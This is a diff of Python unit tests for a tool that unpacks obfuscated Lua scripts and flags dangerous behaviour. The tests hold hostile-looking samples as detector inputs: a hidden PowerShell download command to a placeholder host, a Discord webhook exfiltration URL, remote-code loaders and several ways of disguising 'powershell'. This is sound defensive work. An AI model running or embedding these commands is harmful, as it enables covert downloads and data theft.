@@ -46,9 +46,11 @@ class Unpackers(unittest.TestCase):
     def test_luraph13(self):
         for junk in (2, 4, 11):
             result = self.one(samples.luraph13(junk=junk), "Luraph 13")
-            own, script = result.functions
+            own, *script = result.functions
             self.assertLessEqual({t for t in samples.OWN if len(t) > 7}, set(own))
-            self.assertEqual(script, samples.SCRIPT)
+            # one group per function, eight texts in each
+            self.assertEqual(script, [samples.SCRIPT[i:i + 8] for i in range(0, len(samples.SCRIPT), 8)])
+            self.assertEqual(result.names[:2], ["the protector itself", "script, function 1"])
             self.assertTrue(result.mostly)
             self.assertFalse(result.complete)
             self.assertIn("<PACKED DATA>", result.loader)
@@ -65,6 +67,13 @@ class Unpackers(unittest.TestCase):
         self.assertEqual(result.texts[:len(texts)], texts)
         self.assertTrue(result.mostly)
         self.assertFalse(result.complete)
+
+    def test_unknown_luraph_version_is_not_passed_over(self):
+        source = b'--[[ Luraph Obfuscator v99.1 ]] return f("LPH?' + b"zyxw~!" * 60 + b'")'
+        result = self.one(source, "Luraph")
+        self.assertIn("99.1", result.label)
+        self.assertTrue(scan.scan(source).blind)
+        self.assertEqual(report.describe("a.lua", source)[0], report.UNREADABLE)
 
     def test_unknown_luraph14(self):
         result = self.one(samples.luraph14(), "Luraph 14")
@@ -157,7 +166,66 @@ class Scan(unittest.TestCase):
     def test_base64_text(self):
         import base64
         hidden = base64.b64encode(b"https://discord.com/api/webhooks/1/abc").decode()
-        self.assertIn("sends data to a chat or paste site", self.rules(f'f("{hidden}")'.encode()))
+        self.assertIn("can send data to a chat or upload site", self.rules(f'f("{hidden}")'.encode()))
+
+    def test_other_ways_to_hide_text(self):
+        import base64
+        hidden = (b'f("power".."sh".."ell")', b"f(string.char(112,111,119,101,114,115,104,101,108,108))",
+                  b'f("' + b"powershell -x".hex().encode() + b'")',
+                  b'f("' + base64.b64encode("powershell -x".encode("utf-16-le")) + b'")')
+        for source in hidden:
+            self.assertIn("starts programs", self.rules(source), source)
+
+    def test_utf16_script(self):
+        for codec in ("utf-16", "utf-16-le"):
+            data = "powershell -w hidden iwr http://a.example/x".encode(codec)
+            self.assertEqual(files.kind(data), "text")
+            self.assertLessEqual({"starts programs", "hides a command", "downloads files"},
+                                 {rule for _, rule in scan.scan(data, "a.ps1").hits})
+
+    def test_switched_off_code(self):
+        for source in (b'--[[ os.execute("x") ]] print(1)', b'-- os.execute("x")\nprint(1)', b"--[==[ ]] os.execute('x') ]==]"):
+            found = scan.scan(source)
+            self.assertIsNone(found.level, source)
+            self.assertIn((scan.HIGH, "starts programs"), found.off)
+
+    def test_working_code_cannot_pose_as_a_comment(self):
+        for source in (b"x = '--[[' os.execute('x') --]]", b'--\ros.execute("x")', b"don't -- os.execute('x')",
+                       b'// --[[\nos.execute("x") --]]', b'x="a\\z\n --[[" os.execute("x") y="]]"', b"# --[[\nos.execute('x') --]]",
+                       b'x="\\\r\n--[[" os.execute("x") --]]', b"`--[[` os.execute('x') --]]"):
+            self.assertEqual(scan.scan(source).level, scan.HIGH, source)
+        self.assertEqual(scan.scan(b"-- iex $x", "a.ps1").level, scan.HIGH)
+
+    def test_declared_but_not_used(self):
+        named = b"ffi.cdef[[ int URLDownloadToFileA(int); ]] "
+        found = scan.scan(named)
+        self.assertNotEqual(found.level, scan.HIGH)
+        self.assertTrue(found.declared)
+        for used in (b"lib.URLDownloadToFileA(1)", b'ffi.load("x")[n](1)', b"ffi.C[n](1)", b'lib["\\85RLDownloadToFileA"](1)'):
+            self.assertEqual(scan.scan(named + used).level, scan.HIGH, used)
+
+    def test_downloaded_code(self):
+        for source in (b"loadstring(r.body)()", b"load(response)()", b'loadstring(game:HttpGet("x"))()', b"loadstring(http.get(x))()"):
+            self.assertIn("runs downloaded text as code", self.rules(source))
+        for source in (b"images.load(r.body)", b"cfg:load(response)", b"load(settings)"):
+            self.assertNotIn("runs downloaded text as code", self.rules(source))
+
+    def test_paste_site_is_a_note(self):
+        self.assertEqual(scan.scan(b'http.get("https://pastebin.com/raw/abc")').level, scan.NOTE)
+        self.assertEqual(scan.scan(b'http.post("https://pastebin.com/api/api_post.php")').level, scan.HIGH)
+
+    def test_webhook_key_is_not_repeated(self):
+        found = scan.scan(b'f("https://discord.com/api/webhooks/12/se-CR_et")')
+        self.assertEqual(found.urls, ["https://discord.com/api/webhooks/12/(key hidden)"])
+
+    def test_unknown_protector(self):
+        data = random.Random(1).randbytes(9000)
+        import base64
+        code = b"local function f(a) return a end local x = '%s' return f(x)"
+        self.assertTrue(scan.scan(code % base64.b64encode(data)).blind)
+        self.assertTrue(scan.scan(code % data.hex().encode()).blind)
+        self.assertFalse(scan.scan(code % base64.b64encode(b"\x89PNG\r\n\x1a\n" + data)).blind)
+        self.assertFalse(scan.scan(base64.b64encode(data)).blind)  # only settings
 
     def test_text_inside_a_protector(self):
         self.assertIn("starts programs", self.rules(samples.ironbrew2(TEXTS * 5)))
@@ -179,35 +247,36 @@ class Report(unittest.TestCase):
     def test_names_the_function(self):
         texts = ["local function", "return value", "readfile", "URLDownloadToFileA", "string.format and table.concat",
                  "print the result of the function", "another readable text that fills the data"]
-        result, headings, lines = report.describe("a.lua", samples.moonsec(texts))
+        result, headings, lines, _ = report.describe("a.lua", samples.moonsec(texts))
         self.assertEqual(result, "READ IT FIRST")
         self.assertEqual(headings, ["Goes online", "Files"])
         self.assertIn("| 0 | Goes online, Files | `URLDownloadToFileA`, `readfile` |", lines)
 
     def test_says_when_the_lists_are_incomplete(self):
-        result, _, lines = report.describe("a.lua", samples.luraph14())
+        result, _, lines, _ = report.describe("a.lua", samples.luraph14())
         self.assertEqual(result, "Not fully readable")
         self.assertIn("incomplete", "\n".join(lines))
 
     def test_file_names_and_downloads(self):
         self.assertEqual(report.file_names('run("C:\\\\a b\\\\x.exe", "csgo/sound/s.wav") y.z'), ["b\\\\x.exe", "csgo/sound/s.wav"])
-        _, _, lines = report.describe("a.lua", b"get('https://a.example/pack.zip', 'https://b.example/forum')")
+        _, _, lines, _ = report.describe("a.lua", b"get('https://a.example/pack.zip', 'https://b.example/forum')")
         self.assertIn("**Points straight at a file, so probably a download:** `https://a.example/pack.zip`", lines)
 
     def test_mostly_read_luraph_file(self):
-        result, _, lines = report.describe("a.lua", samples.luraph13())
+        result, _, lines, _ = report.describe("a.lua", samples.luraph13())
         self.assertEqual(result, "Nothing bad found, small parts unread")
-        self.assertIn("| the script | Files, Clipboard, Runs text as code | `clipboard`, `loadstring`, `readfile` |", lines)
+        self.assertIn("| script, function 1 | Files, Clipboard | `clipboard`, `readfile` |", lines)
+        self.assertIn("| script, function 2 | Runs text as code | `loadstring` |", lines)
         self.assertNotIn("incomplete", "\n".join(lines))
 
     def test_harmless_script(self):
-        result, headings, lines = report.describe("a.lua", b"local speed = 5\nprint(speed)")
+        result, headings, lines, _ = report.describe("a.lua", b"local speed = 5\nprint(speed)")
         self.assertEqual((result, headings), ("Nothing bad found", []))
         self.assertNotIn("speed", "\n".join(lines))
 
     def test_script_cannot_add_markdown(self):
         source = b'x = "https://a.example/`![x](https://b.example/p.png)|" readfile("a`|b.exe")'
-        _, _, lines = report.describe("a`|\n# b.lua", source)
+        _, _, lines, _ = report.describe("a`|\n# b.lua", source)
         text = "\n".join(lines)
         self.assertNotIn("![x]", text.replace("`https://a.example/'![x]`", ""))
         self.assertNotIn("\n# b", text)
@@ -226,6 +295,52 @@ class Files(unittest.TestCase):
                 handle.write(outer.getvalue())
             names = [e.name for e in files.walk(folder)]
         self.assertEqual(names, ["c.zip", "c.zip >> b.zip", "c.zip >> b.zip >> a.lua"])
+
+    def folder(self, **contents):
+        folder = tempfile.TemporaryDirectory()
+        self.addCleanup(folder.cleanup)
+        for name, data in contents.items():
+            with open(os.path.join(folder.name, name), "wb") as handle:
+                handle.write(data)
+        return folder.name
+
+    @staticmethod
+    def locked_zip(data):
+        """A zip that says its file is locked. The flag is set by hand, Python cannot make such files."""
+        out = io.BytesIO()
+        with zipfile.ZipFile(out, "w") as z:
+            z.writestr("a.lua", data)
+        raw = bytearray(out.getvalue())
+        raw[6] |= 1
+        raw[raw.index(b"PK\1\2") + 8] |= 1
+        return bytes(raw)
+
+    def test_locked_zip(self):
+        entry = [e for e in files.walk(self.folder(z=self.locked_zip("print(1)"))) if e.problem][0]
+        self.assertIsNone(entry.same_as)
+        self.assertIn("NOT CHECKED", entry.problem)
+        entry = [e for e in files.walk(self.folder(z=self.locked_zip("print(1)"), zz=b"print(1)")) if e.problem][0]
+        self.assertEqual(entry.same_as, "zz")
+
+    @unittest.skipUnless(files._tar_program(), "no program for other archives here")
+    def test_other_archives(self):
+        import subprocess
+        folder = self.folder(**{"a.lua": b"print(1)", "b.lua": b"print(2)"})
+        for name, form in (("x.7z", "7zip"), ("x.tar", "ustar"), ("x.tgz", "ustar")):
+            target = os.path.join(self.folder(), name)
+            subprocess.run([files._tar_program(), *(["-z"] if name == "x.tgz" else []), "--format", form, "-cf", target,
+                            "-C", folder, "a.lua", "b.lua"], check=True)
+            found = list(files.walk(target))
+            self.assertEqual([e.name for e in found], [name, name + " >> a.lua", name + " >> b.lua"])
+            self.assertEqual([e.data for e in found[1:]], [b"print(1)", b"print(2)"])
+            with open(target, "rb") as handle:
+                cut = handle.read()[:-700 if name == "x.tar" else -30]
+            broken = list(files.walk(self.folder(x=cut[:1100] if name == "x.tar" else cut)))
+            self.assertTrue(any(e.problem for e in broken), name)
+
+    def test_other_archive_without_a_program_for_it(self):
+        with mock.patch.object(files, "_tar_program", lambda: None):
+            self.assertIn("NOT CHECKED", list(files.walk(self.folder(x=b"Rar!\x1a\7\0")))[-1].problem)
 
     def test_damaged_zip_is_reported(self):
         with tempfile.TemporaryDirectory() as folder:
@@ -290,8 +405,39 @@ class CommandLine(unittest.TestCase):
         with open(target, encoding="utf-8") as handle:
             text = handle.read()
         self.assertIn("| `bad.lua` | READ IT FIRST |", text)
-        self.assertIn("- `fake.lua`: this is a windows program, not a script", text)
+        self.assertIn("| `fake.lua` | PROGRAM, not a script |", text)
+        self.assertIn("- **Starts programs:** `WinExec`", text)
         self.assertEqual(self.run_cli("report", self.folder, "-o", target)[0], 2)
+
+    def test_check(self):
+        self.write("note.lua", b'http.get("https://pastebin.com/raw/abc")')
+        for args in (("check", self.folder), (self.folder,), (self.folder, "--jobs", "2")):
+            code, out, _ = self.run_cli(*args)
+            self.assertEqual(code, 1)
+            self.assertIn("READ IT FIRST: bad.lua", out)
+            self.assertIn("read the note: note.lua", out)
+            self.assertIn("PROGRAM, not a script: fake.lua", out)
+            self.assertNotIn("good.lua", out)
+        self.assertIn("good.lua", self.run_cli("check", self.folder, "--all")[1])
+        self.assertEqual(self.run_cli("check", os.path.join(self.folder, "good.lua"))[0], 0)
+
+    def test_check_in_several_processes(self):
+        for i in range(3):
+            self.write(f"big{i}.lua", b"print(%d)\n" % i * 200_000)
+        one, many = report.check(self.folder, 1), report.check(self.folder, 2)
+        self.assertEqual(one[0], many[0])
+
+    def test_decode(self):
+        self.write("l.lua", samples.luraph13())
+        target = os.path.join(self.folder, "out")
+        code, out, _ = self.run_cli("decode", self.folder, "-o", target)
+        self.assertEqual(code, 0)
+        self.assertIn("2 protected scripts decoded", out)
+        self.assertEqual(sorted(os.listdir(target)), ["001_l.lua.txt", "002_packed.lua.txt"])
+        with open(os.path.join(target, "001_l.lua.txt"), encoding="utf-8") as handle:
+            text = handle.read()
+        self.assertIn("--- script, function 1 ---\nset_event_callback\nget_local_player\n", text)
+        self.assertEqual(self.run_cli("decode", self.folder, "-o", target)[0], 2)
 
     def test_unpack_never_overwrites(self):
         target = os.path.join(self.folder, "out")
